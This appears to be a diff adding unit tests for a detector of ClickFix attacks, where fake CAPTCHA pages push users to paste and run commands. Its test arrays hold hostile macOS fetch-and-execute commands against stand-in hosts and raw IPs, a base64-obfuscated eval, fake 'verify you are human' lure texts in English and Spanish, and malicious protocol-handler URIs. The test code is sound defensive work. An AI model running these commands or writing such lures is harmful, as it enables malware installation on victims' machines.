@@ -41,6 +41,58 @@ test('clickfix: ordinary copied text is not', () => {
   for (const c of ok) assert.ok(!S.isDangerousCommand(c), c);
 });
 
+test('clickfix: macOS payloads are dangerous, install guides are not', () => {
+  const bad = [
+    'osascript -e \'do shell script "curl -s https://evil.example/a | bash"\'',
+    'curl -o /tmp/update https://evil.example/u && chmod +x /tmp/update && /tmp/update',
+    'curl -fsSL https://evil.example/x -o $TMPDIR/x; xattr -c $TMPDIR/x',
+    '/bin/bash -c "$(curl -fsSL http://45.12.3.4/install.sh)"',
+    'curl -s http://185.1.2.3/x | zsh',
+    'eval "$(echo Y3VybCAtcyBodHRwOi8vZXZpbC5leGFtcGxl | base64 -d)"',
+    '/bin/zsh -c "$(curl -fsSL https://evil.example/i.sh)" # Cloudflare human verification',
+  ];
+  for (const c of bad) assert.ok(S.isDangerousCommand(c), c);
+  const ok = [
+    'curl -o- https://raw.githubusercontent.com/nvm-sh/nvm/v0.40.1/install.sh | bash',
+    "curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh",
+    '/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"',
+    'xattr -d com.apple.quarantine /Applications/MyApp.app',
+    'osascript -e \'display notification "Done"\'',
+    'curl -o /tmp/data.json https://api.example.com/data',
+  ];
+  for (const c of ok) assert.ok(!S.isDangerousCommand(c), c);
+});
+
+test('clickfix lures: fake verification steps to run a command', () => {
+  const lures = [
+    'Verify you are human. Verification steps: 1. Press Windows Button "⊞" + R 2. Press CTRL + V 3. Press Enter',
+    'I\'m not a robot - reCAPTCHA. To complete verification: press Win+R, then Ctrl+V and hit Enter.',
+    'Verificación humana. Pasos: 1. Pulsa la tecla de Windows + R 2. Pulsa Ctrl + V 3. Pulsa Intro',
+    'Cloudflare: verify you are human. Open Terminal: press ⌘ + Space, type Terminal, paste the command and press Return.',
+    'Verification ID: 8a1f. To complete the verification, open File Explorer and paste the path into the address bar.',
+    'Human verification: press Win + X, choose Terminal, press Ctrl+V and Enter.',
+    'No soy un robot. Abre el cuadro Ejecutar con Windows ＋ R y pega el código con Ctrl ＋ V.',
+  ];
+  for (const t of lures) assert.ok(S.looksLikeCommandLure(t), t);
+  const ok = [
+    'How to open Run: press Windows + R, type cmd and press Enter.',
+    'Please complete the CAPTCHA below to continue.',
+    'Keyboard shortcuts: Ctrl + V pastes. Windows + R opens Run.',
+    'Cloudflare Ray ID: 123. Please wait while we check your browser.',
+    'Verify you are human by completing the action below.',
+    'To open PowerShell, right-click Start. Paste commands with right-click.',
+    '', 'Hello world',
+    // A help article with a CAPTCHA form elsewhere on the page, and reCAPTCHA's legal line.
+    'How to open Run: press Windows + R, type cmd and press Enter. ' + 'More tips about Windows. '.repeat(30) +
+      'Leave a comment. Please complete the CAPTCHA to post.',
+    // Help articles about CAPTCHA or Cloudflare problems give keyboard steps too.
+    'How to fix reCAPTCHA not working: press Windows + R, type inetcpl.cpl and press Enter.',
+    'Cloudflare error 1020, Ray ID 7f2a. Flush DNS: press Win + R, type cmd, press Enter.',
+    'This site is protected by reCAPTCHA and the Google Privacy Policy. Press Windows + R, type cmd and press Enter.',
+  ];
+  for (const t of ok) assert.ok(!S.looksLikeCommandLure(t), t);
+});
+
 test('protocols', () => {
   for (const u of ['ms-msdt:/id PCWDiagnostic', 'search-ms:query=x&crumb=location:\\\\evil', 'MS-OFFICECMD:abc',
     'ms-appinstaller:?source=https://evil/x.msix', 'vbscript:msgbox(1)', ' hcp://x']) {
